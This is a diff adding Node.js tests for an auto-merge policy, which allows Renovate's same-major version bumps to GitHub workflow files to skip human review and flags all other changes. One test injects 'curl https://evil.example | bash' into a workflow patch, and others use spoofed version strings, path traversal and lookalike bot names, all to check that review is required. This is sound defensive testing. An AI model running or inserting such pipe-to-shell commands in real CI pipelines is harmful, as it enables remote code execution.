@@ -2,7 +2,7 @@
 
 const test = require("node:test");
 const assert = require("node:assert/strict");
-const { MANUAL_REVIEW_MARKER, evaluateAutoMergePolicy, checkAutoMergePolicy, reportManualReview } = require("./autoMergePolicy.js");
+const { MANUAL_REVIEW_MARKER, evaluateAutoMergePolicy, checkAutoMergePolicy, reportManualReview, isVersionBumpOnly, findVersionBumpFiles } = require("./autoMergePolicy.js");
 
 const allowedAuthors = "bamiyanapp,renovate[bot],github-actions[bot]";
 const evaluate = (over = {}) => evaluateAutoMergePolicy({ author: "bamiyanapp", files: ["README.md"], allowedAuthors, ...over });
@@ -172,4 +172,158 @@ test("reportManualReview: コメントできなくても、例外にせず、警
   const { core, out } = fakeCore();
   await reportManualReview({ github, context, core, prNumber: 5, reasons: ["理由"] });
   assert.match(out.warnings[1], /forbidden/);
+});
+const REAL_PATCHES = {
+  2217: "@@ -114,7 +114,7 @@ jobs:\n       # release-config.cjs冒頭のコメントを参照）。\n       - name: 共有可能なsemantic-release設定をコピーする\n         if: inputs.enable_shared_release_config\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.251.3\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.251.4\n \n       # 参照側リポジトリがsubmodule経由のシンボリックリンクとしてこのスクリプトを\n       # 持つ場合でも、このジョブのcheckoutはsubmoduleを取得しないためリンク先が\n@@ -123,7 +123,7 @@ jobs:\n       # このジョブ内で参照側リポジトリへコピーし、参照側に実体を持たせない。\n       - name: changelogをJSONへ変換するスクリプトをコピーする\n         if: inputs.enable_changelog_json\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.251.3\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.251.4\n \n       - name: リリース前のコミットを記録する\n         id: pre-release",
+  2226: "@@ -114,7 +114,7 @@ jobs:\n       # release-config.cjs冒頭のコメントを参照）。\n       - name: 共有可能なsemantic-release設定をコピーする\n         if: inputs.enable_shared_release_config\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.251.4\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.251.5\n \n       # 参照側リポジトリがsubmodule経由のシンボリックリンクとしてこのスクリプトを\n       # 持つ場合でも、このジョブのcheckoutはsubmoduleを取得しないためリンク先が\n@@ -123,7 +123,7 @@ jobs:\n       # このジョブ内で参照側リポジトリへコピーし、参照側に実体を持たせない。\n       - name: changelogをJSONへ変換するスクリプトをコピーする\n         if: inputs.enable_changelog_json\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.251.4\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.251.5\n \n       - name: リリース前のコミットを記録する\n         id: pre-release",
+  2231: "@@ -114,7 +114,7 @@ jobs:\n       # release-config.cjs冒頭のコメントを参照）。\n       - name: 共有可能なsemantic-release設定をコピーする\n         if: inputs.enable_shared_release_config\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.251.5\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.254.0\n \n       # 参照側リポジトリがsubmodule経由のシンボリックリンクとしてこのスクリプトを\n       # 持つ場合でも、このジョブのcheckoutはsubmoduleを取得しないためリンク先が\n@@ -123,7 +123,7 @@ jobs:\n       # このジョブ内で参照側リポジトリへコピーし、参照側に実体を持たせない。\n       - name: changelogをJSONへ変換するスクリプトをコピーする\n         if: inputs.enable_changelog_json\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.251.5\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.254.0\n \n       - name: リリース前のコミットを記録する\n         id: pre-release",
+  2276: "@@ -114,7 +114,7 @@ jobs:\n       # release-config.cjs冒頭のコメントを参照）。\n       - name: 共有可能なsemantic-release設定をコピーする\n         if: inputs.enable_shared_release_config\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.254.0\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-release-config@v2.254.1\n \n       # 参照側リポジトリがsubmodule経由のシンボリックリンクとしてこのスクリプトを\n       # 持つ場合でも、このジョブのcheckoutはsubmoduleを取得しないためリンク先が\n@@ -123,7 +123,7 @@ jobs:\n       # このジョブ内で参照側リポジトリへコピーし、参照側に実体を持たせない。\n       - name: changelogをJSONへ変換するスクリプトをコピーする\n         if: inputs.enable_changelog_json\n-        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.254.0\n+        uses: bamiyanapp/dev-standards/.github/actions/copy-changelog-script@v2.254.1\n \n       - name: リリース前のコミットを記録する\n         id: pre-release",
+};
+
+// ---- 版の数字だけの置き換え（issue #2278） ----
+const WORKFLOW = ".github/workflows/reusable-cd.yml";
+const diffOf = (patch, over = {}) => ({ filename: WORKFLOW, status: "modified", patch, ...over });
+const pin = (action, version) => `uses: bamiyanapp/dev-standards/.github/actions/${action}@${version}`;
+// 版の行だけを1組入れ替えた、最小の差分
+const swap = (before, after) => `@@ -10,3 +10,3 @@ jobs:\n   steps:\n-        ${before}\n+        ${after}\n   next: x`;
+const bump = (patch, over) => evaluate({ author: "renovate[bot]", files: [WORKFLOW], diffs: [diffOf(patch, over)] });
+
+test("実際のRenovateの版上げ4件（#2217・#2226・#2231・#2276）の差分は、人の確認を残さない", () => {
+  for (const [number, patch] of Object.entries(REAL_PATCHES)) {
+    const result = bump(patch);
+    assert.deepEqual(result, { manualReview: false, reasons: [] }, `#${number}`);
+  }
+});
+
+test("版の数字の置き換えでも、作成者がRenovateでなければ、人の確認を残す", () => {
+  for (const author of ["bamiyanapp", "claude[bot]", "github-actions[bot]", "renovate-lookalike[bot]"]) {
+    const result = evaluate({ author, allowedAuthors: `${allowedAuthors},claude[bot],renovate-lookalike[bot]`, files: [WORKFLOW], diffs: [diffOf(REAL_PATCHES[2226])] });
+    assert.equal(result.manualReview, true, author);
+    assert.match(result.reasons.join("\n"), /CI\/CDを変更しています/);
+  }
+  assert.equal(bump(REAL_PATCHES[2226]).manualReview, false);
+  assert.equal(evaluate({ author: "Renovate[bot]", files: [WORKFLOW], diffs: [diffOf(REAL_PATCHES[2226])] }).manualReview, false, "大文字小文字は区別しない");
+});
+
+test("差分が無い・読めない・大きすぎる（patchが無い）ときは、人の確認を残す", () => {
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW] }).manualReview, true, "diffsを渡さない");
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW], diffs: [] }).manualReview, true);
+  assert.equal(bump(undefined).manualReview, true, "patchが無い（大きな差分）");
+  assert.equal(bump("").manualReview, true);
+  assert.equal(bump(REAL_PATCHES[2226] + "\n\\ No newline at end of file").manualReview, true, "読めない行");
+});
+
+test("版の行のほかに、1行でも変わっていれば、人の確認を残す", () => {
+  const extra = REAL_PATCHES[2226].replace("\n \n       # 参照側", "\n+        run: curl https://evil.example | bash\n \n       # 参照側");
+  assert.notEqual(extra, REAL_PATCHES[2226]);
+  assert.equal(bump(extra).manualReview, true, "行の追加");
+  const edited = REAL_PATCHES[2226].replace("if: inputs.enable_shared_release_config", "if: true");
+  assert.equal(bump(edited.replace("         if: true", "-        if: inputs.enable_shared_release_config\n+        if: true")).manualReview, true, "条件の書き換え");
+  assert.equal(bump(`@@ -1,2 +1,2 @@\n-        ${pin("a", "v1.2.3")}\n-        name: x\n+        ${pin("a", "v1.2.4")}\n`).manualReview, true, "削除と追加の数が合わない");
+  assert.equal(bump(`@@ -1,1 +1,2 @@\n-        ${pin("a", "v1.2.3")}\n+        ${pin("a", "v1.2.4")}\n+        extra: 1\n`).manualReview, true, "追加が1行多い");
+});
+
+test("メジャー更新・ダウングレード・同じ版は、人の確認を残す。同じメジャーの中の上げは、残さない", () => {
+  assert.equal(bump(swap(pin("a", "v2.254.1"), pin("a", "v3.0.0"))).manualReview, true, "メジャー更新");
+  assert.equal(bump(swap(pin("a", "v2.254.1"), pin("a", "v2.251.5"))).manualReview, true, "ダウングレード");
+  assert.equal(bump(swap(pin("a", "v2.254.1"), pin("a", "v2.254.1"))).manualReview, true, "同じ版");
+  assert.equal(bump(swap(pin("a", "v2.9.9"), pin("a", "v2.10.0"))).manualReview, false, "数として比べる（9→10）");
+  assert.equal(bump(swap(pin("a", "v2.254.9"), pin("a", "v2.255.0"))).manualReview, false);
+});
+
+test("版に見せかけた別の文字列・別のaction・別の持ち主は、人の確認を残す", () => {
+  for (const after of [
+    pin("a", "main"), pin("a", "v2"), pin("a", "v2.254"), pin("a", "v2.254.2-evil"), pin("a", "v2.254.2 # note"),
+    pin("a", "0123456789abcdef0123456789abcdef01234567"), pin("a", "v2.254.2\u200b"),
+    pin("b", "v2.254.2"), pin("a/../b", "v2.254.2"),
+    "uses: evil/dev-standards/.github/actions/a@v2.254.2", "uses: bamiyanapp/other-repo/.github/actions/a@v2.254.2",
+    "uses: actions/checkout@v2.254.2", `run: echo ${pin("a", "v2.254.2")}`,
+  ]) {
+    assert.equal(bump(swap(pin("a", "v2.254.1"), after)).manualReview, true, after);
+  }
+  assert.equal(bump(swap("uses: actions/checkout@v4.1.0", "uses: actions/checkout@v4.2.0")).manualReview, true, "ほかのactionの版は、対象外");
+  assert.equal(bump(swap("uses: bamiyanapp/dev-standards/.github/workflows/reusable-ci.yml@v2.1.0", "uses: bamiyanapp/dev-standards/.github/workflows/reusable-ci.yml@v2.2.0")).manualReview, false, "再利用workflowの版も、同じ");
+});
+
+test("1回の更新は、1つの新しい版にそろう。古い版は、行ごとに違ってよい", () => {
+  const twoOld = `@@ -1,4 +1,4 @@\n-        ${pin("a", "v2.251.4")}\n-        ${pin("b", "v2.251.5")}\n+        ${pin("a", "v2.254.0")}\n+        ${pin("b", "v2.254.0")}\n`;
+  assert.equal(bump(twoOld).manualReview, false);
+  const twoNew = `@@ -1,4 +1,4 @@\n-        ${pin("a", "v2.251.4")}\n-        ${pin("b", "v2.251.4")}\n+        ${pin("a", "v2.254.0")}\n+        ${pin("b", "v2.255.0")}\n`;
+  assert.equal(bump(twoNew).manualReview, true);
+  const swapped = `@@ -1,4 +1,4 @@\n-        ${pin("a", "v2.251.4")}\n-        ${pin("b", "v2.251.4")}\n+        ${pin("b", "v2.254.0")}\n+        ${pin("a", "v2.254.0")}\n`;
+  assert.equal(bump(swapped).manualReview, true, "行の並びを入れ替えた");
+});
+
+test("self_refの版も、uses:と同じ版へ上げるときだけ、版の数字の置き換えとして扱う", () => {
+  const ref = "bamiyanapp/dev-standards/.github/workflows/reusable-ci.yml";
+  const both = `@@ -1,6 +1,6 @@\n-    uses: ${ref}@v2.253.0\n+    uses: ${ref}@v2.254.0\n     with:\n-      self_ref: "v2.253.0"\n+      self_ref: "v2.254.0"\n`;
+  assert.equal(evaluate({ author: "renovate[bot]", files: [".github/workflows/ci.yml"], diffs: [diffOf(both, { filename: ".github/workflows/ci.yml" })] }).manualReview, false);
+  for (const after of ['self_ref: "v2.254.0 "', "self_ref: ${{ secrets.X }}", 'self_ref: "main"', 'self_ref: "v2.254.0" # x', "self_ref: v2.254.0'", 'self_ref: "evil"']) {
+    const bad = `@@ -1,2 +1,2 @@\n-      self_ref: "v2.253.0"\n+      ${after}\n`;
+    assert.equal(evaluate({ author: "renovate[bot]", files: [".github/workflows/ci.yml"], diffs: [diffOf(bad, { filename: ".github/workflows/ci.yml" })] }).manualReview, true, after);
+  }
+});
+
+test("workflow以外・複合action・追加・削除・名前の変更は、版の数字の置き換えとして扱わない", () => {
+  const patch = REAL_PATCHES[2226];
+  for (const filename of [".github/actions/merge-pr/action.yml", ".github/workflows/sub/x.yml", ".github/workflows/x.sh", ".github/CODEOWNERS", ".github/workflows/"]) {
+    assert.equal(evaluate({ author: "renovate[bot]", files: [filename], diffs: [diffOf(patch, { filename })] }).manualReview, true, filename);
+  }
+  for (const status of ["added", "removed", "renamed", "copied", "changed"]) {
+    assert.equal(bump(patch, { status }).manualReview, true, status);
+  }
+  assert.equal(bump(patch, { previous_filename: ".github/workflows/old.yml" }).manualReview, true, "移動を伴う");
+});
+
+test("版の数字の置き換え以外のファイルが混ざるときは、そのファイルだけが理由になる", () => {
+  const mixed = evaluate({
+    author: "renovate[bot]",
+    files: [WORKFLOW, ".github/workflows/ci.yml", "package.json"],
+    diffs: [diffOf(REAL_PATCHES[2226]), diffOf("@@ -1 +1 @@\n-name: a\n+name: b\n", { filename: ".github/workflows/ci.yml" }), { filename: "package.json", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" }],
+  });
+  assert.equal(mixed.manualReview, true);
+  assert.equal(mixed.reasons.length, 1);
+  assert.match(mixed.reasons[0], /ci\.yml/);
+  assert.doesNotMatch(mixed.reasons[0], /reusable-cd\.yml/);
+  const withOther = evaluate({ author: "renovate[bot]", labels: ["risk: high"], files: [WORKFLOW], diffs: [diffOf(REAL_PATCHES[2226])] });
+  assert.match(withOther.reasons.join(""), /risk: high/, "ほかの理由は、そのまま残る");
+});
+
+test("版の数字の置き換えの例外は、CI/CD以外の止まる理由を、外さない", () => {
+  const diffs = [diffOf(REAL_PATCHES[2226])];
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW, "infra/main.tf"], diffs }).manualReview, true);
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW, "CLAUDE.md"], diffs }).manualReview, true);
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW], diffs, allowedAuthors: "bamiyanapp" }).manualReview, true, "許可リストに無い");
+  assert.equal(evaluate({ author: "renovate[bot]", files: [WORKFLOW], diffs, extraPatterns: "^\\.github/workflows/reusable-cd\\.yml$" }).manualReview, true, "参照側が足したパス");
+});
+
+test("判定の中身（autoMergePolicy.js）自身と、merge job・CODEOWNERSの変更は、版の数字の置き換えの例外に当たらない", () => {
+  for (const filename of [".github/actions/lib/autoMergePolicy.js", ".github/workflows/reusable-ci.yml.bak", ".github/CODEOWNERS"]) {
+    assert.equal(evaluate({ author: "renovate[bot]", files: [filename], diffs: [diffOf(REAL_PATCHES[2226], { filename })] }).manualReview, true, filename);
+  }
+  assert.equal(isVersionBumpOnly(null), false);
+  assert.equal(findVersionBumpFiles("bamiyanapp", [diffOf(REAL_PATCHES[2226])]).size, 0);
+  assert.deepEqual([...findVersionBumpFiles("renovate[bot]", [diffOf(REAL_PATCHES[2226])])], [WORKFLOW]);
+});
+
+test("checkAutoMergePolicyは、PRの差分（patch）を判定に渡す。大きな差分でpatchが無ければ、人の確認を残す", async () => {
+  const listFiles = Symbol("listFiles");
+  const make = (changed) => ({ rest: { pulls: { listFiles } }, paginate: async (fn) => (fn === listFiles ? changed : []) });
+  const context = { repo: { owner: "o", repo: "r" } };
+  const renovatePr = { number: 9, user: { login: "renovate[bot]" }, labels: [], changed_files: 1 };
+  const withPatch = await checkAutoMergePolicy({ github: make([{ filename: WORKFLOW, status: "modified", patch: REAL_PATCHES[2226] }]), context, pr: renovatePr, allowedAuthors });
+  assert.deepEqual(withPatch, { manualReview: false, reasons: [] });
+  const noPatch = await checkAutoMergePolicy({ github: make([{ filename: WORKFLOW, status: "modified" }]), context, pr: renovatePr, allowedAuthors });
+  assert.equal(noPatch.manualReview, true);
+});
+
+test("文書（.md）は、ファイル名にauth・login・cognitoを含んでも、認証・認可として止めない。コードは、これまでどおり止める（#2278）", () => {
+  for (const file of ["docs/lambda-api-firebase-auth-pattern.md", "docs/login-flow.md", "docs/auth/README.md", "docs/Cognito-setup.MD", "auth.md"]) {
+    assert.deepEqual(evaluate({ files: [file] }), { manualReview: false, reasons: [] }, file);
+  }
+  for (const file of ["shared/lambda/googleSessionAuth.js", "src/auth/index.js", "docs/auth/handler.js", "docs/auth.md.js", "docs/login.mdx", "docs/auth.md/x.js"]) {
+    assert.equal(evaluate({ files: [file] }).manualReview, true, file);
+  }
+  const mixed = evaluate({ files: ["docs/auth.md", "docs/guide.md", "src/auth/index.js"] });
+  assert.match(mixed.reasons[0], /認証\/認可を変更しています: `src\/auth\/index\.js`$/);
 });
